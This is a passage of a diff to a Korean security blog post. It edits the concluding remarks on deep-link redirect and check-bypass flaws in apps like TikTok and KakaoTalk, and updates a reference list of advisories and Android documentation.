+파라미터로 받은 주소로 그대로 이동시키거나, 파라미터를 추가해 검사를 건너뛰는 것은 웹에서는 오래전부터 알려진 기법이다. 웹이었다면 누군가 진작 찾아 제보했을 법한 문제가 틱톡이나 카카오톡 같은 대형 서비스의 앱에서도 발생하고 있다는 점이 인상 깊었다.
+
+그만큼 웹에서는 이미 익숙한 기법이라도, 앱의 딥링크에서는 아직 통하는 경우가 남아 있을 것이라고 생각한다.
 
 ---
 
 > 참고자료  
 > https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/  
-> https://developer.android.com/training/app-links/create-deeplinks?hl=ko  
+> https://nvd.nist.gov/vuln/detail/CVE-2022-28799  
+> https://developer.android.com/reference/android/webkit/WebView#addJavascriptInterface(java.lang.Object,%20java.lang.String)  
 > https://developer.android.com/reference/android/webkit/JavascriptInterface  
-> https://developer.android.com/guide/components/intents-filters?hl=ko  
-> https://developer.android.com/training/app-links/verify-applinks?hl=ko  
+> https://developer.android.com/develop/ui/views/layout/webapps/native-api-access-jsbridge?hl=ko  
+> https://developer.android.com/training/app-links?hl=ko  
+> https://developer.mozilla.org/ko/docs/Web/Security/Defenses/Same-origin_policy  
